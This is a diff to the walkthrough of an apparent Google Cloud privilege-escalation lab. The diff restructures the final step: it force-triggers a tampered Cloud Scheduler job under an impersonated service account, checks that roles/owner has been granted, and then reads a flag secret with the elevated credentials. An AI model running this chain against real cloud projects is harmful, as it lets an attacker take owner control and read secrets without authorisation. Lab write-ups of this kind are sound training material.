@@ -95,7 +95,7 @@ curl -X PATCH \
 
 ---
 
-## Step 5: Force-Trigger and Read the Flag
+## Step 5: Force-Trigger and Verify the IAM Mutation
 
 ```bash
 # Force-trigger
@@ -103,12 +103,18 @@ gcloud scheduler jobs run pl-cs002-victim-job-SUFFIX \
     --location=REGION --project=PROJECT_ID \
     --impersonate-service-account=pl-prod-cs002-start@PROJECT_ID.iam.gserviceaccount.com
 
-# Wait ~60s, then verify IAM and read flag
+# Wait ~60s, then verify the IAM mutation
 sleep 60
 
 gcloud projects get-iam-policy PROJECT_ID --format=json \
     | jq '.bindings[] | select(.role == "roles/owner") | .members'
+```
 
+## Capture the Flag
+
+Read the CTF flag using starting_sa's own (newly elevated) credentials:
+
+```bash
 gcloud secrets versions access latest \
     --secret=pl-gcp-cloudscheduler-002-flag \
     --project=PROJECT_ID \
